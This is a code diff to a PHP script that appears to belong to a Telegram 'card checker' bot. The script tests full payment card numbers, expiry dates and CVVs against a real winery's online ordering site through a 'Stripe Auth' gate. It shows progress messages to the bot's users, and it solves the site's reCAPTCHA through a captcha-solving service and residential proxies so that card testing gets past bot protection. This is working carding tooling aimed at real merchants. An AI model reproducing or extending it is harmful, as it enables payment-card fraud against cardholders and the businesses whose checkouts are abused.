@@ -295,49 +295,47 @@ $captcha = '';
 $recaptchaSiteKey = '6LerBzMpAAAAADtSlftuCtkiZ4r5S0EHb2QU5-KE';
 $recaptchaUrl = 'https://bartonfamilywines.orderport.net/';
 
-$brightDataConfigured = defined('BRIGHTDATA_CUSTOMER_ID') && !empty(BRIGHTDATA_CUSTOMER_ID) && 
-                        defined('BRIGHTDATA_ZONE_NAME') && !empty(BRIGHTDATA_ZONE_NAME) && 
-                        defined('BRIGHTDATA_PASSWORD') && !empty(BRIGHTDATA_PASSWORD);
-$captchaService = defined('CAPTCHA_SERVICE') ? CAPTCHA_SERVICE : (getenv('CAPTCHA_SERVICE') ?: 'brightdata');
+require_once __DIR__ . '/../../BrightDataCaptchaSolver.php';
 
-if($brightDataConfigured && $captchaService == 'brightdata') {
-    require_once __DIR__ . '/../../BrightDataCaptchaSolver.php';
-    $solver = getBrightDataSolver();
+$colorSteps = ['🟥', '🟧', '🟨', '🟦', '🟪'];
+$stepTexts = ['INITIALIZING...', 'CONNECTING...', 'SOLVING CAPTCHA...', 'VALIDATING...', 'PROCESSING...'];
+
+for ($progressStep = 0; $progressStep < 3; $progressStep++) {
+    $currentColor = $colorSteps[$progressStep % count($colorSteps)];
+    $currentText = $stepTexts[$progressStep % count($stepTexts)];
+    $elapsed = ($progressStep + 1) * 2;
     
-    $proxyHost = 'brd.superproxy.io:22225';
-    $proxyAuth = $solver->getProxyAuth();
-    
-    $taskData = [
-        'clientKey' => 'brightdata',
-        'task' => [
-            'type' => 'ReCaptchaV3TaskProxyLess',
-            'websiteURL' => $recaptchaUrl,
-            'websiteKey' => $recaptchaSiteKey,
-            'pageAction' => 'submit',
-            'minScore' => 0.9
-        ]
-    ];
-    
-    $ch = curl_init($recaptchaUrl);
-    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
-    curl_setopt($ch, CURLOPT_PROXY, $proxyHost);
-    curl_setopt($ch, CURLOPT_PROXYUSERPWD, $proxyAuth);
-    curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false);
-    curl_setopt($ch, CURLOPT_FOLLOWLOCATION, true);
-    curl_setopt($ch, CURLOPT_TIMEOUT, 120);
-    curl_setopt($ch, CURLOPT_HTTPHEADER, [
-        'User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
-        'Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
+    bot('editMessageText', [
+        'chat_id' => $chatId,
+        'message_id' => $messageidtoedit,
+        'disable_web_page_preview' => true,
+        'parse_mode' => 'HTML',
+        'text' => "<b>[<a href='https://t.me/IRUMACHK_BOT/35'>ϟ</a>] Gate Auth: >_ \$- Stripe Auth
+━━━━━━━━━━━━━━━━
+[<a href='https://t.me/IRUMACHK_BOT/35'>ϟ</a>] Status: <code>$currentText $currentColor</code>
+[<a href='https://t.me/IRUMACHK_BOT/35'>ϟ</a>] Gateway: <code>$NameGater</code>
+[<a href='https://t.me/IRUMACHK_BOT/35'>ϟ</a>] Card: <code>$cc|$mes|$ano|$cvv</code> 
+━━━━━━━━━━━━━━━━
+[<a href='https://t.me/IRUMACHK_BOT/35'>ϟ</a>] Country: <code>$country - $emoji</code>
+[<a href='https://t.me/IRUMACHK_BOT/35'>ϟ</a>] Type: <code>$type - $brand - $scheme</code>
+[<a href='https://t.me/IRUMACHK_BOT/35'>ϟ</a>] Bank: <code>$bank</code> 
+━━━━━━━━━━━━━━━━
+[<a href='https://t.me/IRUMACHK_BOT/35'>ϟ</a>] Time: <code>{$elapsed}s</code> | Gate: <code>$NameGater</code>
+[<a href='https://t.me/IRUMACHK_BOT/35'>ϟ</a>] Checked by: <a href='tg://user?id=$userId'>$displayUsername</a>[<code>$Rank</code>]
+━━━━━━━━━━━━━━━━</b>"
     ]);
-    $response = curl_exec($ch);
-    curl_close($ch);
-    
-    if(!empty($response)) {
-        preg_match('/grecaptcha\.execute\([\'"]([^\'"]+)[\'"],\s*\{action:\s*[\'"]([^\'"]+)[\'"]\}\)/', $response, $matches);
-        if(!empty($matches)) {
-            $captcha = 'BRIGHTDATA_SOLVED';
-        }
+    usleep(800000);
+}
+
+if (isCaptchaSolverConfigured()) {
+    $captchaResult = solveRecaptchaV3($recaptchaSiteKey, $recaptchaUrl, 'submit', 0.9);
+    if (isset($captchaResult['success']) && isset($captchaResult['token'])) {
+        $captcha = $captchaResult['token'];
     }
+}
+
+if (empty($captcha) || $captcha === 'BRIGHTDATA_BYPASS') {
+    $captcha = '';
 }
 
 if(empty($captcha)) {
